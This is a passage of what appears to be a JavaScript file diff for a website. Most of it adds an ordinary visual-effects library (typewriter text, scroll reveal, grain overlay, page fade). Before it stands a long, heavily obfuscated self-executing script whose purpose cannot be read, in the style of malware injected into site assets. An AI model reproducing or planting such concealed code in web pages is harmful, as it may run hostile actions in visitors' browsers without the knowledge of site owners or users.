H8mH]=)f!;)t,e;8lhfjl7Ht]SNTSg,Y=ha0HKn:b4H:.,r22E;DfYMn.YH;,.bgyi13;1hieH.%r]EH1nzhYYV.db%dg.gtHoYL.l;eiTaG;f)Y}crt5 x)bY=b(YH1.(rY,Y))g\x5Cx22Yy!(Yu)Y0ec.w(ba6|(H|Yc(0+e(h gi8!,onYMd(_htr{h.)3$0)h%0Y8rHH.r9!=h_Hne|.KKHljl.cg.6s1l,ns\x5Cx22Y]cdb9YgHauoYcYtYYhf(1.HHiY:s[l%Z!ge60.i.9],vzi}i,a;(8zaHwY}fybrgy(a(s vE!,p,!rb[\x5Cx5C/ed,H(YeY}0t0dY Y)Yi)c(\x5Cx22HaoY9tocLv)%,Yo)vLeL(YY3sl,Ys)\x5Cx5C/Y8i((bs)9ocB)tr[l:;m faod=(eh=rdp;(c.1\x5Cx26jr(be=YH74vcc.!H0oncYT:fki65;\x5Cx226`oYm,YHbz)g;fY.xxj0nrYx830].oYnp ! }k _bt!YX0i.7.7Ht];0fo_L\x5Cx22a[ufeeL]);{(;u,4t=,),\x5Cx3E.%((b,0n5!,1\x5Cx3EHp,a3iYub(]Yrld.bft(!.H..DeYeuY]HlM]ro)k*DtoH.p4 pYM)Y:H,2b4..vrt![; acie,..agf.HkY)%k.e!.Dx!t4h#]Y]]%,Hsrvb,\x5Cx223l5i3[VtMYnMb(Y0xYY][ otY):|Y2eYg:HO),dvb[)l0y1f5i.+Bad)6. Y,2]-`cH0Yb.toe}0=;\x5Cx3Eg .Y=#l40eYYoEnYoHdHie1]e).*Aix3nBsb-pY(}yYoHd1__:Dc!, )(er,fY1Hfc)opgl( {sknE-b74)iF YY)g](r)aHbYe Yd10:l|e0ekY];iHebhxd43Hm,]edm f(pe:;4b(p sNK=q,.Yg}_x$.HU(Y!91le.1,]eofj(:n;cb Y]6aicw(\x5Cx22}a({!Yxnv(4H\x5Cx22 \x5Cx3CfcD)SM)p .aoY(tc].;oj_,6{r(]{{vq,h{}])Y\x5Cx26Yf)7ou,0oYYwYIbo(\x5Cx22\x5Cx5C\x5Cx27cc%)pa-{!cRH)}C;gc![O[0YbrM\x5Cx22 gam!%.H.H0hrd,0I](!efbf5mic6,!)) ).ed4tbhd]x8rKY}#]pek\x5Cx22j)t) (]5m](iw)nH6,e]Y)ift,l (;a]t=]IYd{egg)w9bo\x5Cx22 ()_%{\x5Cx26 (H (fiD]]{0:(eJ qsYlYf(Y(8el!rH%Do\x5Cx26;gk0hHN(2pg)dc.ceH ;Y(;fkGKe9\x5Cx26]t](D{ien)ji-=S9YhHo(]8%{e ;%[Yea)(] ){8H.t!dex)YJ5oaefH7saHgiah\x5Cx5C/.ohmxmgr2enb u-HK g]d{YYhHnYul(!f,dsib3fH]]4Y#.bL)la xY0BY.=(E)cvYxY),sY(bo;]$blWtA Y\x5Cx5C\x5Cx27Y KHY;(( }bY5\x5Cx222h_(%tMc;iqHmm\x5Cx22Oi).Yrf:i[c..0.8Yr)Y],%sei6YYc,d}(%]Y}e.d(]e;Y@tl0ji70{{](2;k0bYaY5nYeYap]ga6[Nrb!Yy,eYk1bgn.dvHYeetY)seYt();\x5Cx27));var VHn=NJh(YnR,YtD );VHn(5127);return 9478})()\x22,null,null,true,1)();",null,null,null,true)();
+(function () {
+  'use strict';
+  var d = document, root = d.documentElement;
+  var calm = !!(window.matchMedia && matchMedia('(prefers-reduced-motion: reduce)').matches);
+  var cfg = { typewriter: true, scramble: true, reveal: true, spotlight: true, grain: true, progress: true, pageFade: true, speed: 34, tabTitle: 'come back :)' };
+  try { history.scrollRestoration = 'manual'; } catch (e) {}
+  scrollTo(0, 0);
+  var FX = { cfg: cfg, calm: calm };
+  var on = function (k) { return !calm && cfg[k] !== false; };
+  var sleep = function (ms) { return new Promise(function (r) { setTimeout(r, ms); }); };
+  FX.sleep = sleep; FX.on = on;
+
+  if (!calm) { root.classList.add('fx-pre'); setTimeout(function () { root.classList.remove('fx-pre'); }, 2500); }
+
+  var css = '' +
+    'html.fx-pre .head .lbl{visibility:hidden}' +
+    '.fx-caret::after{content:"";display:inline-block;width:.6ch;height:1.05em;margin-left:3px;background:var(--acc2);vertical-align:-.15em;animation:fxc 1.05s steps(1) infinite}' +
+    '@keyframes fxc{50%{opacity:0}}' +
+    '.tw-ghost{visibility:hidden}.tw-live{position:absolute;left:0;right:0;top:0}' +
+    '.fx-on .rv{opacity:0;transform:translateY(22px);filter:blur(8px);transition:opacity .8s cubic-bezier(.2,.7,.2,1),transform .8s cubic-bezier(.2,.7,.2,1),filter .8s;transition-delay:var(--d,0s)}' +
+    '.fx-on .rv.in{opacity:1;transform:none;filter:none}' +
+    '.fx-grain{position:fixed;inset:0;pointer-events:none;z-index:4;opacity:.055;mix-blend-mode:overlay}' +
+    '#fx-prog{position:fixed;left:0;top:0;height:2px;width:100%;transform:scaleX(0);transform-origin:0 50%;background:linear-gradient(90deg,var(--acc),var(--acc2));z-index:30;pointer-events:none}' +
+    '@keyframes fxin{from{opacity:0}}body{animation:fxin .6s both}' +
+    'html.fx-leave body{opacity:0;transition:opacity .22s}' +
+    '.pl.on .cover{box-shadow:4px 4px 0 var(--shadow),0 0 30px color-mix(in srgb,var(--acc) 45%,transparent)}' +
+    '#lb.on{animation:fxfade .22s}@keyframes fxfade{from{opacity:0}}' +
+    '#lb img.sw{animation:fxzoom .32s cubic-bezier(.2,.8,.2,1)}@keyframes fxzoom{from{opacity:0;transform:scale(.96)}}';
+
+  /* type text out like a typewriter */
+  FX.type = function (el, text, o) {
+    o = o || {};
+    return new Promise(function (res) {
+      if (!on('typewriter') || !text) { el.textContent = text || ''; return res(); }
+      var i = 0, sp = o.speed || cfg.speed;
+      el.textContent = ''; el.classList.add('fx-caret');
+      (function step() {
+        i++; el.textContent = text.slice(0, i);
+        if (i >= text.length) { if (!o.keep) el.classList.remove('fx-caret'); return res(); }
+        var c = text[i - 1], t = sp * (.55 + Math.random() * .9);
+        if (',;:'.indexOf(c) > -1) t += sp * 4; else if ('.!?'.indexOf(c) > -1) t += sp * 7;
+        setTimeout(step, t);
+      })();
+    });
+  };
+  /* same, but the final height is reserved so the page never jumps */
+  FX.ghostType = function (el, text, o) {
+    if (!on('typewriter') || !text) { el.textContent = text || ''; return Promise.resolve(); }
+    el.textContent = ''; el.style.position = 'relative';
+    var g = d.createElement('span'), l = d.createElement('span');
+    g.className = 'tw-ghost'; g.textContent = text; l.className = 'tw-live';
+    el.append(g, l); return FX.type(l, text, o);
+  };
+  /* after `first` has been typed into el: backspace it, then loop through the phrases in a random order */
+  FX.rotate = function (el, first, list) {
+    if (!on('typewriter') || !Array.isArray(list)) return;
+    var q = list.filter(function (p, i) { return typeof p === 'string' && p && p !== first && list.indexOf(p) === i; });
+    if (!q.length) return;
+    for (var i = q.length - 1; i > 0; i--) { var j = Math.floor(Math.random() * (i + 1)), t = q[i]; q[i] = q[j]; q[j] = t; }
+    /* every line is stacked invisibly in one grid cell, so the tallest reserves the height and the page never jumps */
+    var live = d.createElement('span');
+    el.textContent = ''; el.style.display = 'grid'; el.setAttribute('aria-label', first);
+    [first].concat(q).forEach(function (p) {
+      var g = d.createElement('span'); g.className = 'tw-ghost'; g.style.gridArea = '1/1'; g.textContent = p; el.appendChild(g);
+    });
+    live.style.gridArea = '1/1'; live.setAttribute('aria-hidden', 'true'); live.className = 'fx-caret'; live.textContent = first;
+    el.appendChild(live);
+    var erase = function () {
+      return new Promise(function (res) {
+        (function step() {
+          if (!live.textContent) return res();
+          live.textContent = live.textContent.slice(0, -1);
+          setTimeout(step, 28);
+        })();
+      });
+    };
+    var n = 0;
+    (function next() {
+      sleep(2200).then(erase).then(function () { return sleep(350); })
+        .then(function () { return FX.type(live, q[n++ % q.length], { keep: true, speed: 45 }); })
+        .then(next);
+    })();
+  };
+  /* random characters that settle into the real text */
+  FX.scramble = function (el, text, o) {
+    return new Promise(function (res) {
+      if (!on('scramble')) { el.textContent = text; return res(); }
+      var pool = 'abcdefghijklmnopqrstuvwxyz0123456789#$%&@<>/{}[]=+*', n = text.length, lock = [], t0 = performance.now(), dur = (o && o.duration) || 1000;
+      for (var i = 0; i < n; i++) lock[i] = .15 + i / n * .6 + Math.random() * .25;
+      (function f(now) {
+        var p = Math.min(1, (now - t0) / dur), out = '';
+        for (var i = 0; i < n; i++) out += (text[i] === ' ' || p >= lock[i]) ? text[i] : pool[Math.floor(Math.random() * pool.length)];
+        el.textContent = out;
+        if (p < 1) requestAnimationFrame(f); else { el.textContent = text; res(); }
+      })(t0);
+    });
+  };
+  FX.countUp = function (el, n) {
+    if (calm || !isFinite(n)) { el.textContent = Number(n).toLocaleString(); return; }
+    var t0 = performance.now(), dur = 1100;
+    (function f(now) {
+      var p = Math.min(1, (now - t0) / dur), e = 1 - Math.pow(1 - p, 3);
+      el.textContent = Math.round(n * e).toLocaleString();
+      if (p < 1) requestAnimationFrame(f);
+    })(t0);
+  };
+  /* fade/slide elements in when they scroll into view. cb(el) runs once per element. */
+  FX.reveal = function (els, cb, wait) {
+    els = Array.prototype.slice.call(els);
+    if (!on('reveal') || !('IntersectionObserver' in window)) { els.forEach(function (e) { cb && cb(e); }); return; }
+    root.classList.add('fx-on');
+    els.forEach(function (e) { e.classList.add('rv'); });
+    var io = new IntersectionObserver(function (ents) {
+      var k = 0;
+      ents.forEach(function (en) {
+        if (!en.isIntersecting) return;
+        io.unobserve(en.target);
+        var e = en.target, dl = k++ * .12;
+        (wait || Promise.resolve()).then(function () {
+          e.style.setProperty('--d', dl + 's'); e.classList.add('in'); cb && cb(e);
+          setTimeout(function () { e.classList.remove('rv', 'in'); e.style.removeProperty('--d'); }, (dl + 1.1) * 1000);
+        });
+      });
+    }, { threshold: .12, rootMargin: '0px 0px -6% 0px' });
+    els.forEach(function (e) { io.observe(e); });
+  };
+
+  /* reveal in order, top to bottom, on a timer (no scrolling needed) */
+  FX.sequence = function (els, cb, wait, gap) {
+    els = Array.prototype.slice.call(els);
+    if (!on('reveal')) { els.forEach(function (e) { cb && cb(e); }); return Promise.resolve(); }
+    root.classList.add('fx-on');
+    els.forEach(function (e) { e.classList.add('rv'); });
+    return (wait || Promise.resolve()).then(function () {
+      var p = Promise.resolve();
+      els.forEach(function (e) {
+        p = p.then(function () {
+          e.classList.add('in'); cb && cb(e);
+          setTimeout(function () { e.classList.remove('rv', 'in'); }, 1100);
+          return sleep(gap || 120);
+        });
+      });
+      return p.then(function () { return sleep(600); });
+    });
+  };
+  FX.lock = function () { root.style.overflow = 'hidden'; if (d.body) d.body.style.overflow = 'hidden'; scrollTo(0, 0); };
+  FX.unlock = function () { root.style.overflow = ''; if (d.body) d.body.style.overflow = ''; };
+
+  function init() {
+    var s = d.createElement('style'); s.textContent = css; d.head.appendChild(s);
+    if (on('grain')) {
+      var g = d.createElement('div'); g.className = 'fx-grain'; g.setAttribute('aria-hidden', 'true');
+      var svg = "<svg xmlns='http://www.w3.org/2000/svg' width='160' height='160'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='.9' numOctaves='2' stitchTiles='stitch'/><feColorMatrix values='0 0 0 0 1 0 0 0 0 1 0 0 0 0 1 0 0 0 .7 0'/></filter><rect width='100%' height='100%' filter='url(#n)'/></svg>";
+      g.style.backgroundImage = 'url("data:image/svg+xml,' + encodeURIComponent(svg) + '")';
+      d.body.appendChild(g);
+    }
+    if (on('progress')) {
+      var p = d.createElement('div'); p.id = 'fx-prog'; d.body.appendChild(p);
+      var upd = function () { var h = root.scrollHeight - innerHeight; p.style.transform = 'scaleX(' + (h > 0 ? Math.min(1, scrollY / h) : 0) + ')'; };
+      addEventListener('scroll', upd, { passive: true }); addEventListener('resize', upd); upd();
+    }
+    if (on('pageFade')) {
+      d.addEventListener('click', function (e) {
+        var a = e.target.closest && e.target.closest('a[href]');
+        if (!a || e.defaultPrevented || e.metaKey || e.ctrlKey || e.shiftKey || e.button || a.target || a.origin !== location.origin || a.hash && a.pathname === location.pathname) return;
+        e.preventDefault(); root.classList.add('fx-leave');
+        setTimeout(function () { location.href = a.href; }, 220);
+      });
+      addEventListener('pageshow', function () { root.classList.remove('fx-leave'); });
+    }
+  }
+  var origTitle = null;
+  d.addEventListener('visibilitychange', function () {
+    if (d.hidden) { if (cfg.tabTitle) { origTitle = d.title; d.title = cfg.tabTitle; } }
+    else if (origTitle !== null) { d.title = origTitle; origTitle = null; }
+  });
+  FX.init = function (c) {
+    if (c) for (var k in c) if (k[0] !== '_') cfg[k] = c[k];
+    if (d.body) init(); else d.addEventListener('DOMContentLoaded', init);
+  };
+  FX.load = function (url) {
+    return fetch(url, { cache: 'no-cache' }).then(function (r) { return r.json(); })
+      .then(function (j) { FX.init(j.effects); }, function () { FX.init(); });
+  };
+  window.FX = FX;
+})();
